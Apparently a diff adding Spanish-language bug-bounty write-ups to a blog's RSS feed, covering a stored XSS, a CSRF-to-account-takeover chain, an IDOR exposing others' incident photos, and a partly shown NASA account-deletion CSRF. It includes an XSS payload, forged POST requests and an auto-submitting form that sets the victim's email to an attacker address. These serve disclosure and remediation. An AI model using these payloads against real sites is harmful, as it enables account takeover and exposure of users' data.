+      <description>Las reglas de cada competición se guardaban en el servidor y se renderizaban sin escapar en el subdominio de la competición. Un organizador podía almacenar HTML y JavaScript que se ejecutaba en el navegador de cualquiera que abriera la página.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>XSS</category>
+      <category>Stored XSS</category>
+      <category>Bug Bounty</category>
+      <category>Web</category>
+      <dc:subject>Alta · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma permite crear competiciones CTF y genera un subdominio propio para cada una. Dentro de ese subdominio, el organizador puede editar las reglas que verán los participantes.</p>
+<p>El contenido del editor se almacenaba en el servidor y se insertaba en la página de reglas sin validación ni escape. Un payload de Cross-Site Scripting quedaba guardado y se ejecutaba cada vez que cualquier visitante abría la página, incluidas sesiones nuevas y recargas posteriores. Es un <strong>Stored XSS</strong> persistente en el dominio de cada competición.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma CTF con competiciones alojadas en subdominios por evento.</li>
+<li><strong>Endpoint:</strong> <code>/rules</code> en el subdominio de cada competición (<code>https://&lt;competicion&gt;.***.com/rules</code>), donde se publican las reglas que edita el organizador.</li>
+<li><strong>Autenticación:</strong> cuenta de organizador para almacenar el contenido; cualquier visitante lo ejecuta.</li>
+<li><strong>Alcance:</strong> competición de prueba propia.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al crear una competición desde la aplicación principal se obtiene un subdominio con su propio panel de administración. Entre las opciones está el editor de reglas: un campo de texto enriquecido cuyo contenido se muestra después en la página pública de reglas.</p>
+<p>La prueba fue directa: guardar una etiqueta HTML sencilla en el editor y comprobar si el navegador la interpretaba como texto o como marcado. La página la renderizaba como HTML, sin escapar. El paso siguiente era confirmar si el JavaScript asociado se ejecutaba y si el contenido persistía.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-crear-una-competicion-de-prueba"><a class="heading-anchor" href="#1-crear-una-competicion-de-prueba" aria-hidden="true" tabindex="-1">#</a>1. Crear una competición de prueba</h3>
+<p>Crear una competición desde la aplicación principal y acceder a su subdominio:</p>
+<div class="code-block" data-lang="text">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">text</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-text">https://&lt;competicion&gt;.***.com
+</code></pre>
+</div><h3 id="2-almacenar-el-payload-en-las-reglas"><a class="heading-anchor" href="#2-almacenar-el-payload-en-las-reglas" aria-hidden="true" tabindex="-1">#</a>2. Almacenar el payload en las reglas</h3>
+<p>Abrir el editor de reglas de la competición y guardar un contenido de prueba:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">h2</span>&gt;</span>Reglas<span class="hljs-tag">&lt;/<span class="hljs-name">h2</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">x</span> <span class="hljs-attr">onerror</span>=<span class="hljs-string">&quot;alert(document.domain)&quot;</span>&gt;</span>
+</code></pre>
+</div><h3 id="3-verificar-la-persistencia-y-la-ejecucion"><a class="heading-anchor" href="#3-verificar-la-persistencia-y-la-ejecucion" aria-hidden="true" tabindex="-1">#</a>3. Verificar la persistencia y la ejecución</h3>
+<p>Acceder a la página de reglas (<code>/rules</code>). El código se ejecuta automáticamente al cargar. Al recargar la página y al abrirla desde una sesión nueva (ventana de incógnito), el payload vuelve a ejecutarse: está almacenado en el servidor, no reflejado en la URL.</p>
+<p>En la validación se usó únicamente un <code>alert</code> con el dominio como prueba de ejecución, sobre una competición propia y sin afectar a otros usuarios.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El editor guardaba HTML sin sanitizar y la página de reglas lo renderizaba sin codificar la salida.</li>
+<li>El contenido se mostraba a todos los visitantes de la competición, no solo al organizador que lo creó.</li>
+<li>Al vivir en el subdominio de la competición, el script se ejecuta en un origen de confianza para esa competición y sus participantes.</li>
+<li>El fallo es persistente: no requiere volver a enviar nada, basta con que alguien visite la página.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Ejecución de JavaScript arbitrario en el contexto del dominio de cada competición.</li>
+<li>Ejecución automática para cualquier usuario que visite las reglas.</li>
+<li>Posibilidad de actuar en nombre del usuario autenticado, leer información disponible en el navegador o realizar peticiones autenticadas.</li>
+<li>Manipulación del contenido, formularios falsos para robar credenciales o redirecciones a phishing.</li>
+<li>Compromiso de cuentas con más privilegios si un administrador u organizador visita la página afectada.</li>
+<li>Persistencia del ataque hasta que el contenido se elimine o se saneie.</li>
+</ul>
+<p>Clasificación: <strong>Alta</strong> (CVSS 4.0 · 7.1). La víctima solo necesita visitar la página (<code>UI:P</code>), y el impacto sobre la integridad del contenido y de la sesión es alto.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Codificación de salida por contexto:</strong> escapar el contenido del editor al renderizarlo en HTML, atributos o JavaScript.</li>
+<li><strong>Saneamiento con lista blanca:</strong> si se permite HTML enriquecido, procesarlo en el servidor con una librería de sanitización y permitir solo etiquetas y atributos seguros.</li>
+<li><strong>CSP estricta:</strong> bloquear scripts inline y solo permitir orígenes propios con <code>nonce</code> o hashes.</li>
+<li><strong>Cookies protegidas:</strong> <code>HttpOnly</code>, <code>Secure</code> y <code>SameSite</code> para limitar el alcance de una ejecución.</li>
+<li><strong>Aislamiento de subdominios:</strong> no compartir cookies ni orígenes de confianza entre la aplicación principal y los subdominios de competiciones.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Todo campo que un usuario guarda y otro lee es un candidato a XSS almacenado, aunque lo rellene un &quot;organizador&quot;. Cuanto más privilegiado sea quien visita la página, más grave es el fallo. Y si el contenido se muestra en un subdominio con sesiones compartidas, el impacto puede cruzar la frontera de la competición.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>CSRF en la edición de perfil: cambiar el correo de la víctima y tomar su cuenta</title>
+      <link>https://wbossw.github.io/posts/csrf-account-takeover-perfil/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/csrf-account-takeover-perfil/</guid>
+      <pubDate>Thu, 02 Apr 2026 00:00:00 GMT</pubDate>
+      
+      <description>El formulario que actualiza los datos del usuario no llevaba token CSRF ni validaba el origen. Como permitía cambiar el email, un enlace malicioso bastaba para quedarse con la cuenta.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>CSRF</category>
+      <category>Account Takeover</category>
+      <category>Bug Bounty</category>
+      <category>Web</category>
+      <dc:subject>Media · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>El formulario de edición de perfil permitía modificar nombre, género, DNI/NIE y correo electrónico, pero no incluía ninguna protección anti-CSRF: ni token, ni validación de <code>Origin</code>/<code>Referer</code>, ni confirmación por parte del usuario. La petición se autenticaba únicamente con la cookie de sesión.</p>
+<p>Por separado, un CSRF en el perfil sería un fallo molesto. El problema es que entre los campos editables estaba el correo. Cambiarlo por uno controlado por el atacante y lanzar después el flujo de recuperación de contraseña convertía el CSRF en un <strong>Account Takeover</strong> completo.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> tienda online con área de cliente y gestión de datos personales.</li>
+<li><strong>Endpoints implicados:</strong> <code>/candidate-profile/</code> (formulario de perfil) y <code>/wp-content/plugins/gaportal/public/controller.php</code> (controlador que procesa la actualización).</li>
+<li><strong>Autenticación:</strong> cookie de sesión.</li>
+<li><strong>Alcance:</strong> cuentas de prueba propias; no se tocaron datos de clientes reales.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>El formulario de perfil enviaba un <code>POST</code> clásico con los datos del usuario. Al interceptarlo con Burp llamaron la atención tres cosas:</p>
+<ol>
+<li>No había ningún campo oculto con token CSRF.</li>
+<li>El servidor aceptaba la petición aunque se eliminaran las cabeceras <code>Origin</code> y <code>Referer</code>.</li>
+<li>El correo electrónico se actualizaba directamente, sin pedir la contraseña actual ni enviar una confirmación a la dirección anterior.</li>
+</ol>
+<p>El último punto era la pieza que faltaba para cerrar la cadena. Si el correo se podía cambiar desde una petición forjada, el resto del flujo de recuperación trabajaba ya a favor del atacante.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-confirmar-que-la-actualizacion-no-valida-el-origen"><a class="heading-anchor" href="#1-confirmar-que-la-actualizacion-no-valida-el-origen" aria-hidden="true" tabindex="-1">#</a>1. Confirmar que la actualización no valida el origen</h3>
+<p>Se partió de dos cuentas de prueba: una víctima con sesión iniciada y una cuenta atacante. Desde Burp se repitió la petición de actualización quitando <code>Origin</code> y <code>Referer</code>; la respuesta seguía siendo correcta y el perfil cambiaba.</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/wp-content/plugins/gaportal/public/controller.php</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>PHPSESSID=&lt;sesión_de_la_víctima&gt;
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-freedesktop"><span class="hljs-attr">name</span><span class="hljs-operator">=</span>Nombre+cambiado&amp;gender<span class="hljs-operator">=</span>otro&amp;dni<span class="hljs-operator">=</span>00000000A&amp;email<span class="hljs-operator">=</span>attacker%40attacker.example</span>
+</code></pre>
+</div><h3 id="2-formulario-malicioso-con-autoenvio"><a class="heading-anchor" href="#2-formulario-malicioso-con-autoenvio" aria-hidden="true" tabindex="-1">#</a>2. Formulario malicioso con autoenvío</h3>
+<p>El ataque completo cabe en una página HTML servida desde cualquier dominio. El formulario replica los campos del perfil, apunta al controlador vulnerable y se envía solo al cargarse:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">id</span>=<span class="hljs-string">&quot;csrf&quot;</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;https://***.com/wp-content/plugins/gaportal/public/controller.php&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;name&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;Nombre cambiado&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;gender&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;otro&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;dni&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;00000000A&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;email&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;attacker@attacker.example&quot;</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+  <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">&quot;csrf&quot;</span>).<span class="hljs-title function_">submit</span>();
+</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre>
+</div><h3 id="3-de-la-peticion-forjada-al-takeover"><a class="heading-anchor" href="#3-de-la-peticion-forjada-al-takeover" aria-hidden="true" tabindex="-1">#</a>3. De la petición forjada al takeover</h3>
+<ol>
+<li>La víctima, con la sesión abierta en <code>***.com</code>, visita la página del atacante.</li>
+<li>El navegador envía el <code>POST</code> al controlador legítimo junto con la cookie de sesión.</li>
+<li>El servidor procesa la petición sin comprobar su procedencia y actualiza el correo.</li>
+<li>El atacante solicita el restablecimiento de contraseña: el enlace llega a su bandeja.</li>
+<li>Define una contraseña nueva y accede a la cuenta de la víctima.</li>
+</ol>
+<p>En la validación se usó un correo de pruebas bajo un dominio propio y se comprobó únicamente el cambio de sesión con la cuenta de laboratorio.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>No existía un token CSRF asociado a la sesión ni validación de doble envío.</li>
+<li>El backend no verificaba <code>Origin</code>, <code>Referer</code> ni <code>Sec-Fetch-Site</code>.</li>
+<li>Un cambio de correo es una acción crítica, pero se trataba como una edición más del perfil: sin contraseña actual y sin confirmación en la dirección anterior.</li>
+<li>El flujo de recuperación confiaba por completo en el correo almacenado en ese momento.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Modificación no autorizada de datos personales (nombre, género, DNI/NIE y correo).</li>
+<li>Cambio del correo electrónico de la cuenta sin consentimiento del titular.</li>
+<li>Compromiso total de la cuenta (Account Takeover) mediante el restablecimiento de contraseña.</li>
+<li>Pérdida de control del usuario legítimo y posible acceso a información sensible almacenada en su cuenta.</li>
+</ul>
+<p>Clasificación: <strong>Media</strong> (CVSS 4.0 · 6.4). El ataque exige interacción de la víctima (<code>UI:A</code>), pero el impacto sobre la cuenta y sobre los sistemas posteriores es alto.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Token CSRF obligatorio:</strong> único, impredecible y ligado a la sesión; validado en el servidor en cada petición sensible.</li>
+<li><strong>Validación de cabeceras:</strong> comprobar <code>Origin</code> y <code>Referer</code> (o <code>Sec-Fetch-Site</code>) contra el dominio legítimo.</li>
+<li><strong>Reautenticación:</strong> pedir la contraseña actual antes de cambiar datos críticos, especialmente el correo.</li>
+<li><strong>Confirmación en dos pasos:</strong> enviar un enlace de confirmación al correo original y notificar el cambio a la dirección anterior.</li>
+<li><strong>Defensa en profundidad:</strong> MFA para acciones críticas y cookies de sesión con <code>SameSite=Lax</code> o <code>Strict</code>.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Un CSRF no vale por lo que permite hacer, sino por el campo más peligroso que deja tocar. Sobre &quot;cambiar el nombre&quot; es ruido; sobre &quot;cambiar el correo&quot; es un takeover. Al revisar cualquier formulario autenticado, la pregunta correcta es siempre cuál es la peor acción posible con esa petición y qué controles la rodean.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>IDOR en incidencias: leer las incidencias y fotos de otros usuarios cambiando el ID</title>
+      <link>https://wbossw.github.io/posts/idor-incidencias-otros-usuarios/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/idor-incidencias-otros-usuarios/</guid>
+      <pubDate>Fri, 27 Mar 2026 00:00:00 GMT</pubDate>
+      
+      <description>El endpoint de detalle de una incidencia solo comprobaba que hubiera sesión iniciada. Con identificadores numéricos y secuenciales, cualquier usuario podía enumerar las incidencias de los demás y ver nombres, descripciones y fotos adjuntas.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>IDOR</category>
+      <category>Broken Access Control</category>
+      <category>Enumeration</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Alta · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La aplicación permite a los usuarios registrar incidencias con descripción, fotos y datos de contacto. Cada incidencia tiene una URL propia con un identificador numérico y secuencial.</p>
+<p>El backend validaba que el usuario estuviera autenticado, pero no que la incidencia le perteneciera. Bastaba con cambiar el número de la URL para leer la incidencia completa de otra persona: nombre, foto de perfil, descripción, imágenes adjuntas e información contextual del reporte.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> aplicación ciudadana para reportar y dar seguimiento a incidencias.</li>
+<li><strong>Endpoint:</strong> <code>/incidents/{id}</code> (detalle de una incidencia).</li>
+<li><strong>Autenticación:</strong> cuenta de usuario básica; no se requiere ningún rol especial.</li>
+<li><strong>Alcance:</strong> cuentas e incidencias de prueba propias; solo se consultaron los identificadores estrictamente necesarios para demostrar el fallo.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al crear una incidencia de prueba, la aplicación redirige a una URL con esta forma:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17492</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión&gt;
+</code></pre>
+</div><p>El identificador es un entero correlativo. Al cambiar el último dígito por el de la incidencia anterior, la respuesta no fue un error de permisos: fue el detalle completo de una incidencia ajena. La respuesta incluía el nombre del usuario, su foto de perfil, la descripción del problema, las imágenes adjuntas y metadatos del reporte.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-crear-una-cuenta-y-una-incidencia-propia"><a class="heading-anchor" href="#1-crear-una-cuenta-y-una-incidencia-propia" aria-hidden="true" tabindex="-1">#</a>1. Crear una cuenta y una incidencia propia</h3>
+<p>Registrarse en la plataforma, iniciar sesión y crear una incidencia de prueba. Anotar el identificador asignado:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17492</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión&gt;
+</code></pre>
+</div><h3 id="2-cambiar-el-identificador"><a class="heading-anchor" href="#2-cambiar-el-identificador" aria-hidden="true" tabindex="-1">#</a>2. Cambiar el identificador</h3>
+<p>Sustituir el identificador por el de otra incidencia, por ejemplo el anterior:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17491</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión&gt;
+</code></pre>
+</div><h3 id="3-observar-la-respuesta"><a class="heading-anchor" href="#3-observar-la-respuesta" aria-hidden="true" tabindex="-1">#</a>3. Observar la respuesta</h3>
+<p>El servidor devuelve <code>200 OK</code> con la incidencia de otro usuario: nombre, foto de perfil, descripción, imágenes adjuntas e información contextual. No hay comprobación de propiedad ni de permisos.</p>
+<h3 id="4-confirmar-la-enumeracion"><a class="heading-anchor" href="#4-confirmar-la-enumeracion" aria-hidden="true" tabindex="-1">#</a>4. Confirmar la enumeración</h3>
+<p>Repetir el proceso con varios identificadores consecutivos para comprobar que el acceso no es casualidad, sino que cualquier cuenta autenticada puede recorrer el listado completo.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El backend comprobaba la autenticación, pero no la autorización a nivel de objeto.</li>
+<li>El identificador era numérico y secuencial, lo que convierte un fallo puntual en una enumeración masiva.</li>
+<li>La interfaz solo mostraba las incidencias propias, pero el endpoint respondía a cualquier identificador válido.</li>
+<li>No había límite de peticiones ni detección de patrones de enumeración.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Acceso no autorizado a información sensible de otros usuarios.</li>
+<li>Exposición del nombre, la foto de perfil, la descripción y las imágenes adjuntas de cada incidencia.</li>
+<li>Recolección masiva de datos personales mediante enumeración.</li>
+<li>Posible incumplimiento de normativas de protección de datos (GDPR).</li>
+<li>Base para ataques de ingeniería social usando información real de las víctimas.</li>
+<li>Impacto alto en confidencialidad; sin modificación ni borrado de datos.</li>
+</ul>
+<p>Clasificación: <strong>Alta</strong> (CVSS 4.0 · 8.7).</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Autorización a nivel de objeto:</strong> verificar en cada petición que el usuario autenticado es propietario de la incidencia o tiene permisos explícitos.</li>
+<li><strong>Validación en backend:</strong> no confiar en que la interfaz solo muestre las incidencias propias.</li>
+<li><strong>Identificadores no predecibles:</strong> sustituir los IDs secuenciales por UUID u otros identificadores aleatorios.</li>
+<li><strong>Limitar la enumeración:</strong> detección de patrones sospechosos y rate limiting por usuario.</li>
+<li><strong>Respuestas controladas:</strong> devolver <code>403</code> o <code>404</code> genéricos cuando no se tenga autorización, sin filtrar si el recurso existe.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Un IDOR no necesita nada sofisticado: muchas veces es un número que se puede cambiar a mano. Lo que marca la diferencia es el dato expuesto. Aquí no era solo un identificador interno, sino fotos, descripciones y datos personales de terceros. Si el identificador es secuencial y el objeto contiene información sensible, la enumeración es cuestión de minutos.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>CSRF en la NASA Subscription Service: eliminar la cuenta de una víctima sin su consentimiento</title>
+      <link>https://wbossw.github.io/posts/csrf-nasa-subscription-service-borrado-cuenta/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/csrf-nasa-subscription-service-borrado-cuenta/</guid>
+      <pubDate>Fri, 27 Feb 2026 00:00:00 GMT</pubDate>
+      
+      <description>El servicio de suscripciones de la NASA no incluía token CSRF ni pedía la contraseña al tramitar la baja. Mientras la víctima mantenía la sesión iniciada, visitar una página maliciosa bastaba para borrar su cuenta de forma permanente.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>CSRF</category>
+      <category>Web</category>
+      <category>Bug Bounty</category>
+      <category>OWASP</category>
+      <dc:subject>Baja · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>El servicio de suscripciones de la NASA (<code>pds.nasa.gov</code>) permite gestionar la suscripción y darse de baja de la cuenta. La acción de baja se enviaba mediante un <code>POST</code> autenticado únicamente por la cookie de sesión, sin token CSRF, sin validar el origen de la petición y sin solicitar la contraseña ni una confirmación adicional.</p>
+<p>Como consecuencia, un atacante podía construir una página con un formulario oculto apuntando al endpoint de baja. Si una víctima autenticada visitaba esa página, el navegador enviaba la petición con su propia sesión y la cuenta quedaba eliminada de forma permanente sin que ella lo hubiera pedido.</p>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>El flujo de baja de la suscripción se completaba con una petición <code>POST</code> al endpoint <code>nu_unsubscribe_response.cfm</code>. Al interceptar la petición se observó que:</p>
+<ol>
+<li>No había ningún campo oculto con token CSRF ni cabecera anti-CSRF asociada a la sesión.</li>
+<li>El servidor no rechazaba la petición cuando faltaban las cabeceras <code>Origin</code> y <code>Referer</code>.</li>
+<li>No se solicitaba la contraseña actual ni una confirmación explícita antes de ejecutar una acción destructiva e irreversible.</li>
+</ol>
+<p>El endpoint confiaba exclusivamente en la cookie de sesión que el navegador envía automáticamente en cualquier petición hacia el dominio. Con esas condiciones, un formulario alojado en otro dominio podía reproducir la baja completa.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-construir-la-pagina-maliciosa"><a class="heading-anchor" href="#1-construir-la-pagina-maliciosa" aria-hidden="true" tabindex="-1">#</a>1. Construir la página maliciosa</h3>
+<p>Se crea un documento HTML con un formulario oculto que apunta al endpoint de baja y se envía automáticamente con JavaScript al cargar la página:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
